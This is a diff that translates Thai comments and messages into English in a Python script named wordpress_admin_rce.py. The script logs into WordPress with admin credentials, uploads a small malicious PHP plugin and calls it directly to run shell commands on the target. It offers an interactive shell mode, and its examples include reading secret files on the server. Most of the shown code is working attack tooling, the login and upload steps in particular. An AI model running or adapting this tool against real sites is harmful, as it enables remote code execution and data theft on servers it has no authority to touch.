@@ -1,21 +1,22 @@
 #!/usr/bin/env python3
 """WordPress admin -> RCE via malicious plugin upload.
 
-ใช้เมื่อได้ credential ของ user ที่มีสิทธิ์ ``install_plugins`` (admin)
-สคริปต์จะสร้าง plugin PHP ขนาดเล็ก อัปโหลดผ่านหน้า Plugins > Add New > Upload
-แล้วเรียกไฟล์ plugin ตรงๆ เพื่อรันคำสั่ง shell บนเครื่องเป้าหมาย
+Use when you have credentials for a user with the ``install_plugins``
+permission (admin). The script builds a small PHP plugin, uploads it through
+Plugins > Add New > Upload, then calls the plugin file directly to run shell
+commands on the target.
 
-ตัวอย่าง
--------
+Examples
+--------
 python tools/wordpress_admin_rce.py --url http://target --user admin --pass 'P@ssw0rd' --cmd id
 python tools/wordpress_admin_rce.py --url http://target --user admin --pass 'P@ssw0rd' --cmd "cat /var/www/html/secret_*"
 python tools/wordpress_admin_rce.py --url http://target --user admin --pass 'P@ssw0rd' --shell
 
-หมายเหตุ:
-- ต้องมีสิทธิ์ติดตั้ง plugin (ปกติคือ admin) และโฟลเดอร์ wp-content/plugins เขียนได้
-- ถ้า siteurl ใน DB ชี้ไป host อื่น (เช่น IP ภายใน) ต้องใช้ allow_redirects=False
-  และยึด cookie ไว้ สคริปต์นี้ทำแบบนั้นอยู่แล้ว
-- ไฟล์ plugin ที่อัปโหลดเรียกตรงได้เลย ไม่ต้อง activate
+Notes:
+- the user must be allowed to install plugins (normally admin) and wp-content/plugins must be writable
+- if siteurl in the DB points at another host (e.g. an internal IP), use allow_redirects=False
+  and keep the cookies; this script already does that
+- the uploaded plugin file can be called directly; no activation needed
 """
 
 import argparse
@@ -28,9 +29,9 @@ import zipfile
 try:
     import requests
 except ImportError:
-    sys.exit("ต้องติดตั้ง requests ก่อน: pip install requests")
+    sys.exit("requests is required: pip install requests")
 
-try:  # ข้อความไทยบน Windows console (cp874)
+try:  # keep UTF-8 output readable on the Windows console (cp874)
     sys.stdout.reconfigure(encoding="utf-8")
 except Exception:
     pass
@@ -89,20 +90,20 @@ def login(session, base, user, password):
     }
     session.post(base + "/wp-login.php", data=data, timeout=20, allow_redirects=False)
     if not any("wordpress_logged_in" in c.name for c in session.cookies):
-        raise SystemExit("[-] login failed: ไม่ได้ cookie wordpress_logged_in (ตรวจ user/pass/URL)")
+        raise SystemExit("[-] login failed: no wordpress_logged_in cookie (check user/pass/URL)")
     chk = session.get(base + "/wp-admin/", timeout=20, allow_redirects=False)
     if chk.status_code != 200 or "dashboard" not in chk.text.lower():
-        raise SystemExit("[-] login ได้แต่เข้า wp-admin ไม่ได้ (สิทธิ์ไม่พอ หรือ redirect ผิด host)")
+        raise SystemExit("[-] logged in but cannot enter wp-admin (not enough rights, or redirect to the wrong host)")
     print("[+] logged in as %s (wp-admin OK)" % user)
 
 
 def upload(session, base, archive):
     r = session.get(base + "/wp-admin/plugin-install.php?tab=upload", timeout=30)
     if r.status_code != 200:
-        raise SystemExit("[-] เปิดหน้า upload plugin ไม่ได้: %s" % r.status_code)
+        raise SystemExit("[-] cannot open the plugin upload page: %s" % r.status_code)
     m = re.search(r'name="_wpnonce" value="([^"]+)"', r.text)
     if not m:
-        raise SystemExit("[-] ไม่พบ _wpnonce (หน้านี้ถูกปิดหรือสิทธิ์ไม่พอ)")
+        raise SystemExit("[-] _wpnonce not found (page disabled or not enough rights)")
     with open(archive, "rb") as fh:
         files = {"pluginzip": (os.path.basename(archive), fh, "application/zip")}
         data = {"_wpnonce": m.group(1), "install-plugin-submit": "Install Now"}
@@ -112,7 +113,7 @@ def upload(session, base, archive):
     if "Plugin installed successfully" in text or "installed successfully" in text:
         print("[+] plugin installed")
     elif "exists" in text.lower() or "already" in text.lower():
-        print("[*] plugin มีอยู่แล้ว ใช้ของเดิมต่อ")
+        print("[*] plugin already exists, reusing it")
     else:
         print("[*] upload response: %s -> %s" % (r.status_code, text[:160]))
 
@@ -131,8 +132,8 @@ def main():
     ap.add_argument("--user", default="admin")
     ap.add_argument("--pass", dest="password", default="password")
     ap.add_argument("--cmd", default="id")
-    ap.add_argument("--slug", default="secwp", help="ชื่อโฟลเดอร์/ไฟล์ plugin")
-    ap.add_argument("--shell", action="store_true", help="อ่านคำสั่งจาก stdin วนไปเรื่อยๆ")
+    ap.add_argument("--slug", default="secwp", help="plugin folder/file name")
+    ap.add_argument("--shell", action="store_true", help="read commands from stdin in a loop")
     args = ap.parse_args()
 
     base = args.url.rstrip("/")
